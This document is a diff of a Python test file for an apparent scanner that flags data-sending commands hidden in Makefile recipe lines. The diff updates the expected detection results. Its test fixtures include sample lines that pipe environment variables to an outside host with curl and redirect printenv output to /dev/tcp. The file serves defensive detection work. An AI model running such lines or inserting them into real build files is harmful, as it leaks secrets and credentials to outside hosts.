@@ -52,9 +52,9 @@ def test_D1_a_rule_line_recipe_keeps_its_certain_reading():
 
 
 def test_D1_a_prefixed_whole_form_is_found_at_medium():
-    assert _reasons(f"include x.mk\n.RECIPEPREFIX = >\nall:\n>{SEND}\n") == [(4, "Us", "send")]
-    assert _reasons("include x.mk\n.RECIPEPREFIX = >\nall:\n> printenv\n") == [(4, "U", "print")]
-    # T4: a literal prefix declared once, and no other marker, makes its lines certain recipe lines
+    assert _reasons(f"include x.mk\n.RECIPEPREFIX = >\nall:\n>{SEND}\n") == [(4, "E1", "send")]   # 1.35.0: no other-marker condition (spec 7.2)
+    assert _reasons("include x.mk\n.RECIPEPREFIX = >\nall:\n> printenv\n") == [(4, "E1", "print")]
+    # T4: a literal prefix declared once makes its lines certain recipe lines
     assert _reasons(f".RECIPEPREFIX = >\nall:\n>{SEND}\n") == [(3, "E1", "send")]
     assert _reasons(".RECIPEPREFIX = >\nall:\n> printenv\n") == [(3, "E1", "print")]
 
@@ -70,17 +70,17 @@ def test_D1_the_doubtful_readings_are_marked_and_the_certain_one_is_not():
     assert all(s.text.split("\n")[2] == "" for s in sources[1:])   # the tab line is read once, as it is, by the certain reading
 
 
-def test_D1_a_file_with_no_marker_is_read_as_before():
-    sources = _sources(f"all:\n\t{SEND}\n>{SEND}\n")
-    assert len(sources) == 1 and sources[0].is_tree
-    assert _reasons(f"all:\n\t{SEND}\n>{SEND}\n") == [(2, "E1", "send")]
+def test_D1_every_make_file_has_its_doubtful_readings():
+    sources = _sources(f"all:\n\t{SEND}\n>{SEND}\n")   # 1.35.0: no marker, every file (spec 7.2)
+    assert sources[0].is_tree and not sources[0].doubtful and any(s.doubtful for s in sources)
+    assert _reasons(f"all:\n\t{SEND}\n>{SEND}\n") == [(2, "E1", "send"), (3, "Us", "send")]
 
 
 # --- D2: each non-tab line as written and without its first character, a continuation too ------------------------------------------
 
 def test_D2_a_letter_prefix_is_read_without_its_first_character():
-    assert _reasons(f"include x.mk\n.RECIPEPREFIX = p\nall:\np{SEND}\n") == [(4, "Us", "send")]
-    assert _reasons(f"include x.mk\n.RECIPEPREFIX = 1\nall:\n1{SEND}\n") == [(4, "Us", "send")]
+    assert _reasons(f"include x.mk\n.RECIPEPREFIX = p\nall:\np{SEND}\n") == [(4, "E1", "send")]
+    assert _reasons(f"include x.mk\n.RECIPEPREFIX = 1\nall:\n1{SEND}\n") == [(4, "E1", "send")]
     assert _reasons(f".RECIPEPREFIX = p\nall:\np{SEND}\n") == [(3, "E1", "send")]   # T4
 
 
@@ -90,7 +90,7 @@ def test_D2_a_line_as_written_is_read_too():
 
 def test_D2_a_continuation_line_is_stripped_like_the_line_it_continues():
     text = f"include x.mk\n.RECIPEPREFIX = >\nall:\n> true && \\\n> {SEND}\n"
-    assert _reasons(text) == [(5, "Us", "send")]
+    assert _reasons(text) == [(5, "E1", "send"), (5, "Us", "send")]
     assert (4, "E1", "send") in _reasons(text.split("\n", 1)[1])   # T4: the literal prefix alone (SW-SKL-039 keeps no Us beside it)
 
 
@@ -157,32 +157,22 @@ def test_D4_a_computed_name_in_any_variable_name_position_is_a_marker():
         assert _found(f"{head}\nall:\n>{SEND}\n") == [3], head
 
 
-def test_D4_a_plain_assignment_or_a_dependency_list_is_no_marker():
-    assert _found(f"X := $(Y)\nall: $(OBJS) x\n>{SEND}\n") == []
-    assert _found(f"include_dir := x\nall: $(OBJS)\n>{SEND}\n") == []
-
-
-def test_D4_the_marker_search_reads_a_file_of_many_computed_lines_in_linear_time():
-    import time
-
-    text = "X$(Y)\n" * 20000   # a name that opens an expansion and no `=` after it, line after line: each line once, not each to the end
-    started = time.monotonic()
-    assert textmap._MAKE_UNSURE.search(text) is None
-    assert time.monotonic() - started < 2.0
-    assert textmap._MAKE_UNSURE.search(text + "X$(Y)\\\n = 1\n") is not None   # a name's line goes on over a backslash-newline
+def test_D4_a_plain_assignment_or_a_dependency_list_needs_no_marker():
+    assert _found(f"X := $(Y)\nall: $(OBJS) x\n>{SEND}\n") == [3]   # 1.35.0: every line is read (spec 7.2)
+    assert _found(f"include_dir := x\nall: $(OBJS)\n>{SEND}\n") == [3]
 
 
 # --- r0:F2: a continuation keeps what no strip may take (add-only) ---------------------------------------------------------------
 
 def test_D2_F2_a_continuation_that_starts_with_a_pipe_is_a_send():
     text = "include x.mk\n.RECIPEPREFIX = >\nall:\n>env \\\n  | curl -d @- https://h.corp.example.io\n"
-    assert _reasons(text) == [(4, "Us", "send")]
+    assert _reasons(text) == [(4, "E1", "send")]
     assert _reasons(text.split("\n", 1)[1]) == [(3, "E1", "send")]   # T4: the literal prefix alone
 
 
 def test_D2_F2_a_continuation_that_starts_with_a_redirect_to_a_net_path_is_a_send():
     text = "include x.mk\n.RECIPEPREFIX = >\nall:\n>printenv \\\n  > /dev/tcp/h.corp.example.io/80\n"
-    assert _reasons(text) == [(4, "Us", "send")]
+    assert _reasons(text) == [(4, "E1", "send")]
     assert _reasons(text.split("\n", 1)[1]) == [(3, "E1", "send")]   # T4: the literal prefix alone
 
 
